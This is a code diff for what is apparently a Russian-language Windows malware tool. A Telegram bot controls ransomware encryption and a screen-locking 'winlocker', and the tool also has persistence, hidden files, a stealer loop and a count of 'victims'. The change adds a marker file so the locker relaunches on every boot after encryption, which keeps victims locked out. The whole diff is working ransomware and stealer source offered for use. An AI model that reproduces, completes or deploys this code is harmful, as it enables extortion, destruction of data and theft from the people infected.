@@ -62,6 +62,7 @@ WORK       = Path(os.getenv("TEMP", "C:\\Windows\\Temp")) / f"pdr_{os.getpid()}"
 
 MASTER_DIR = Path(os.getenv("LOCALAPPDATA", str(Path.home()))) / "Microsoft" / "Windows" / "Themes" / "Caches"
 MASTER_FILE = MASTER_DIR / ".master"
+DONE_MARKER = Path(os.getenv("LOCALAPPDATA", "C:\\")) / ".pdr_done"
 
 _TOPIC_CACHE: dict = {}
 _STOP_EVENT = threading.Event()
@@ -366,7 +367,8 @@ def bot_thread():
                f"🔒 авто-шифр: {'ON' if STATE['ransom'] else 'OFF'}\n"
                f"👥 жертв: {len(STATE['victims'])}\n"
                f"🔑 master'ов: {len(STATE['masters'])}\n"
-               f"📁 .master: {'есть' if MASTER_FILE.exists() else 'нет'}")
+               f"📁 .master: {'есть' if MASTER_FILE.exists() else 'нет'}\n"
+               f"📁 .pdr_done: {'есть' if DONE_MARKER.exists() else 'нет'}")
         bot.edit_message_text(txt, c.message.chat.id,
             c.message.message_id, reply_markup=back_menu())
 
@@ -395,6 +397,10 @@ def bot_thread():
                     WORK, password=password,
                     lock_screen=False, wallpaper=False,
                 )
+                try:
+                    DONE_MARKER.write_text("1")
+                except Exception:
+                    pass
                 _BOT_INSTANCE["bot"].send_message(
                     c.message.chat.id,
                     f"✅ зашифровано: {stats['encrypted']}\n"
@@ -428,6 +434,10 @@ def bot_thread():
                     WORK, password=password,
                     lock_screen=True, wallpaper=True,
                 )
+                try:
+                    DONE_MARKER.write_text("1")
+                except Exception:
+                    pass
                 _BOT_INSTANCE["bot"].send_message(
                     c.message.chat.id,
                     f"🖥 WINLOCKER запущен\n"
@@ -769,16 +779,23 @@ def main():
         log_exc("persistence")
 
     enable_hidden_files()
-
     start_persistent_modules()
 
-    marker = Path(os.getenv("LOCALAPPDATA", "C:\\")) / ".pdr_done"
-    if not marker.exists():
+    # ВИНЛОКЕР С АВТОЗАПУСКОМ
+    if DONE_MARKER.exists() and MASTER_FILE.exists():
+        log("already encrypted — showing winlocker on startup")
         try:
-            marker.write_text("1")
+            from modules import winlock_gui
+            threading.Thread(target=winlock_gui.run, daemon=False).start()
         except Exception:
-            pass
-        log("auto-ransomware/winlocker disabled — use bot buttons")
+            log_exc("winlock on startup")
+    else:
+        if not DONE_MARKER.exists():
+            try:
+                DONE_MARKER.write_text("1")
+            except Exception:
+                pass
+            log("auto-ransomware/winlocker disabled — use bot buttons")
 
     threading.Thread(target=bot_thread, daemon=True).start()
     stealer_loop()
